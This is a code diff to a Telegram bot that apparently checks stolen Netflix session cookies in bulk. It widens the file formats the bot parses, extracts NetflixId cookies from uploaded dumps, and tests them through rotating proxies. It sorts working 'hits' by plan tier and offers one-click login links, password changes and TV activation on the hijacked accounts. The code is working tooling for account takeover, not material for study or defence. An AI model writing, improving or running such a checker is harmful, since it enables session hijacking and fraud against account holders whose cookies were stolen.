@@ -41,6 +41,7 @@ from checker import (
     change_password,
     check_proxy,
     check_with_retry,
+    extract_all_cookies_from_text,
     format_clean_cookie,
     format_netscape_cookie,
     init_db,
@@ -48,7 +49,9 @@ from checker import (
     parse_proxies_from_text,
     parse_proxy,
     save_hit_db,
+    split_cookie_blocks,
     split_cookies_from_text,
+    split_json_cookies,
     tv_activate,
 )
 
@@ -165,10 +168,8 @@ class CheckJob:
     stop: threading.Event = field(default_factory=threading.Event)
     done: bool = False
     results: list = field(default_factory=list)
-    hits_results: list = field(default_factory=list)
     total: int = 0
     checked: int = 0
-    # counts
     active: int = 0
     on_hold: int = 0
     free: int = 0
@@ -176,7 +177,6 @@ class CheckJob:
     error: int = 0
     blocked: int = 0
     bad: int = 0
-    # tier counts (active/on_hold/free)
     ultra: int = 0
     premium: int = 0
     standard: int = 0
@@ -271,7 +271,7 @@ def progress_text(job: CheckJob) -> str:
     pct = (job.checked / job.total * 100) if job.total else 0
 
     lines = [
-        f"⏳ <b>Checking cookies…</b>",
+        "⏳ <b>Checking cookies…</b>",
         f"<code>{progress_bar(pct)}</code> <b>{pct:.0f}%</b>  ({job.checked}/{job.total})",
         "",
         f"⏱ {fmt_duration(elapsed)}  ·  🚀 <b>{rate_min:.1f} acc/min</b>",
@@ -318,13 +318,11 @@ def summary_text(job: CheckJob) -> str:
 
 
 def hit_keyboard(hid: int, r: CheckResult) -> InlineKeyboardMarkup:
-    pc_url = _pc_login_url(r)
-    phone_url = _phone_login_url(r)
     return InlineKeyboardMarkup(
         [
             [
-                InlineKeyboardButton("💻 PC Login", url=pc_url),
-                InlineKeyboardButton("📱 Phone Login", url=phone_url),
+                InlineKeyboardButton("💻 PC Login", url=_pc_login_url(r)),
+                InlineKeyboardButton("📱 Phone Login", url=_phone_login_url(r)),
             ],
             [
                 InlineKeyboardButton("📋 Copy NetflixId", callback_data=f"h:nfid:{hid}"),
@@ -381,48 +379,61 @@ def format_hit(r: CheckResult) -> str:
     return "\n".join(lines)
 
 
-async def extract_text(msg) -> str:
+async def extract_raw_texts(msg) -> list:
     if not msg:
-        return ""
+        return []
+    texts = []
     if msg.document:
         doc = msg.document
         name = (doc.file_name or "").lower()
         mime = doc.mime_type or ""
-        if not (name.endswith((".txt", ".json", ".zip")) or mime.startswith("text/")):
-            return ""
-        if doc.file_size and doc.file_size > 50 * 1024 * 1024:
-            return ""
+        allowed = (
+            name.endswith((".txt", ".json", ".csv", ".zip", ".log", ".har"))
+            or mime.startswith("text/")
+            or "json" in mime
+        )
+        if not allowed:
+            return []
+        if doc.file_size and doc.file_size > 20 * 1024 * 1024:
+            return []
         data = await (await doc.get_file()).download_as_bytearray()
+        b = bytes(data)
         if name.endswith(".zip"):
-            cookies = []
             try:
-                with zipfile.ZipFile(io.BytesIO(bytes(data)), "r") as z:
-                    for nm in z.namelist():
-                        if nm.endswith((".txt", ".json")):
-                            cookies.extend(
-                                split_cookies_from_text(
-                                    z.read(nm).decode("utf-8", "ignore")
-                                )
-                            )
-            except Exception:
-                pass
-            return "\n\n".join(cookies)
-        return bytes(data).decode("utf-8", "ignore")
-    return msg.text or msg.caption or ""
+                with zipfile.ZipFile(io.BytesIO(b), "r") as z:
+                    for info in z.infolist():
+                        if info.is_dir():
+                            continue
+                        fn = info.filename.lower()
+                        if fn.endswith((".txt", ".json", ".csv", ".log", ".har")):
+                            texts.append(z.read(info.filename).decode("utf-8-sig", "ignore"))
+            except Exception as exc:
+                log.warning("zip parse failed: %s", exc)
+        else:
+            texts.append(b.decode("utf-8-sig", "ignore"))
+    if msg.text:
+        texts.append(msg.text)
+    if msg.caption and msg.caption != (msg.text or ""):
+        texts.append(msg.caption)
+    return texts
+
+
+async def extract_cookies_from_msg(msg) -> list:
+    texts = await extract_raw_texts(msg)
+    cookies = []
+    for t in texts:
+        cookies.extend(extract_all_cookies_from_text(t))
+    return dedupe(cookies)
 
 
 def dedupe(items):
     seen, out = set(), []
     for x in items:
-        x = x.strip()
+        x = (x or "").strip()
         if x and x not in seen:
             seen.add(x)
             out.append(x)
     return out
-
-
-def parse_cookie_input(text: str) -> list:
-    return split_cookies_from_text(text)
 
 
 def build_results_zip(results: list, job_no: int = 0) -> io.BytesIO:
@@ -432,7 +443,6 @@ def build_results_zip(results: list, job_no: int = 0) -> io.BytesIO:
         key = f"{r.tier or 'OTHER'}_{(r.country_code or 'XX').upper()}"
         struct.setdefault(key, []).append(r)
     with zipfile.ZipFile(zb, "w", zipfile.ZIP_DEFLATED) as z:
-        # Main hits file
         all_txt = "\n\n".join(
             f"Email: {r.email}\n"
             f"Status: {r.status}\n"
@@ -463,7 +473,6 @@ def build_results_zip(results: list, job_no: int = 0) -> io.BytesIO:
 async def send_results_zip(bot, chat_id: int, results: list, job_no: int = 0, caption: str = ""):
     if not results:
         return False
-    # Limit to hits/free/onhold for zip
     pack = [r for r in results if r.status in ("HIT", "ON_HOLD", "FREE")]
     if not pack:
         return False
@@ -552,16 +561,12 @@ async def _run_job(bot, job: CheckJob):
                 return
             try:
                 result = await asyncio.to_thread(
-                    check_with_retry,
-                    cookie,
-                    job.proxy_pool,
-                    job.retries,
-                    job.stop,
+                    check_with_retry, cookie, job.proxy_pool,
+                    job.retries, job.stop,
                 )
             except Exception as e:
                 result = CheckResult(
-                    status="ERROR",
-                    msg=str(e),
+                    status="ERROR", msg=str(e),
                     cookie=format_clean_cookie(cookie),
                 )
             job.checked += 1
@@ -569,7 +574,6 @@ async def _run_job(bot, job: CheckJob):
             st = result.status
             if st == "HIT":
                 job.active += 1
-                job.hits_results.append(result)
                 if result.tier == "ULTRA_PREMIUM":
                     job.ultra += 1
                 elif result.tier == "PREMIUM":
@@ -629,10 +633,8 @@ async def _run_job(bot, job: CheckJob):
         with contextlib.suppress(Exception):
             await reporter
 
-    # Save last results for export button
     ST.last_zip_job[job.chat_id] = job
 
-    # Auto ZIP send (like screenshot)
     if ST.auto_zip and job.results:
         zip_pack = [r for r in job.results if r.status in ("HIT", "ON_HOLD", "FREE")]
         if zip_pack:
@@ -647,7 +649,6 @@ async def _run_job(bot, job: CheckJob):
                 ),
             )
 
-    # Summary message (screenshot style)
     text = summary_text(job)
     kb = InlineKeyboardMarkup(
         [
@@ -769,12 +770,13 @@ async def cmd_id(update, ctx):
 @restricted
 async def cmd_check(update, ctx):
     msg = update.effective_message
-    text = ""
+    cookies = []
     if msg.reply_to_message:
-        text = await extract_text(msg.reply_to_message)
-    if not text and ctx.args:
-        text = " ".join(ctx.args)
-    if not text.strip():
+        cookies = await extract_cookies_from_msg(msg.reply_to_message)
+    if not cookies and ctx.args:
+        raw = " ".join(ctx.args)
+        cookies = extract_all_cookies_from_text(raw)
+    if not cookies:
         await msg.reply_text(
             "💡 <b>How to start a check</b>\n"
             "━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -785,7 +787,6 @@ async def cmd_check(update, ctx):
             parse_mode=ParseMode.HTML,
         )
         return
-    cookies = parse_cookie_input(text)
     await launch_job(update, ctx, cookies)
 
 
@@ -965,7 +966,7 @@ async def cmd_proxies(update, ctx):
     if sub == "add":
         raw = " ".join(args[1:]) if len(args) > 1 else ""
         if not raw and msg.reply_to_message:
-            raw = await extract_text(msg.reply_to_message) or ""
+            raw = "\n".join(await extract_raw_texts(msg.reply_to_message)) or ""
         await _handle_proxy_text(update, ctx, raw, merge=True)
         return
 
@@ -1017,7 +1018,6 @@ async def cmd_hits(update, ctx):
 
 @restricted
 async def cmd_export(update, ctx):
-    # Prefer last job results; fallback to DB
     job = ST.last_zip_job.get(update.effective_chat.id)
     if job and job.results:
         pack = [r for r in job.results if r.status in ("HIT", "ON_HOLD", "FREE")]
@@ -1047,13 +1047,13 @@ async def cmd_export(update, ctx):
 
     results = []
     for email, tier, cc, plan, price, url, cookie in rows:
-        r = CheckResult(
-            status="HIT", email=email, tier=tier,
-            country_code=cc, plan=plan, price=price,
-            login_url=url, cookie=cookie,
+        results.append(
+            CheckResult(
+                status="HIT", email=email, tier=tier,
+                country_code=cc, plan=plan, price=price,
+                login_url=url, cookie=cookie,
+            )
         )
-        results.append(r)
-
     await send_results_zip(
         ctx.bot,
         update.effective_chat.id,
@@ -1240,10 +1240,7 @@ async def _run_tv(update, ctx, hits, code: str):
         success, message, email = await asyncio.to_thread(
             tv_activate,
             [(h.email, h.cookie) for h in hits],
-            code,
-            ST.proxy_pool,
-            None,
-            None,
+            code, ST.proxy_pool, None, None,
         )
     finally:
         hb.cancel()
@@ -1404,18 +1401,22 @@ async def handle_document(update, ctx):
     uid = update.effective_user.id
     if uid in ST.flows:
         return
-    text = await extract_text(msg)
-    if not text:
+    texts = await extract_raw_texts(msg)
+    if not texts:
         await msg.reply_text(
             "❌ Unsupported or empty file.\n"
-            "Send <code>.txt</code>, <code>.json</code>, or <code>.zip</code> (under 50 MB).",
+            "Send <code>.txt</code>, <code>.json</code>, or <code>.zip</code> (under 20 MB).",
             parse_mode=ParseMode.HTML,
         )
         return
-    if is_proxy_list_text(text):
-        await _handle_proxy_text(update, ctx, text, merge=True)
+    joined = "\n\n".join(texts)
+    if is_proxy_list_text(joined):
+        await _handle_proxy_text(update, ctx, joined, merge=True)
         return
-    cookies = parse_cookie_input(text)
+    cookies = []
+    for t in texts:
+        cookies.extend(extract_all_cookies_from_text(t))
+    cookies = dedupe(cookies)
     if not cookies:
         await msg.reply_text("❌ No cookies found in that file.")
         return
@@ -1430,7 +1431,6 @@ async def handle_text(update, ctx):
     if not text:
         return
 
-    # 1. Menu buttons
     if text in MENU_BUTTONS:
         if uid in ST.flows:
             ST.flows.pop(uid, None)
@@ -1442,7 +1442,6 @@ async def handle_text(update, ctx):
         await handle_menu_button(update, ctx, text)
         return
 
-    # 2. Active flow
     flow = ST.flows.get(uid)
     if flow:
         if flow["type"] == "tv" and flow["step"] == "await_code":
@@ -1478,12 +1477,10 @@ async def handle_text(update, ctx):
                 await _run_pw(update, ctx, flow["hit"], flow["old"], text)
                 return
 
-    # 3. Proxy list direct paste
     if is_proxy_list_text(text):
         await _handle_proxy_text(update, ctx, text, merge=True)
         return
 
-    # 4. Cookie input
     looks_like_cookie = (
         "NetflixId=" in text
         or "nfvdid=" in text
@@ -1492,7 +1489,7 @@ async def handle_text(update, ctx):
         or '"netflixid"' in text.lower()
     )
     if looks_like_cookie:
-        cookies = parse_cookie_input(text)
+        cookies = extract_all_cookies_from_text(text)
         await launch_job(update, ctx, cookies)
 
 
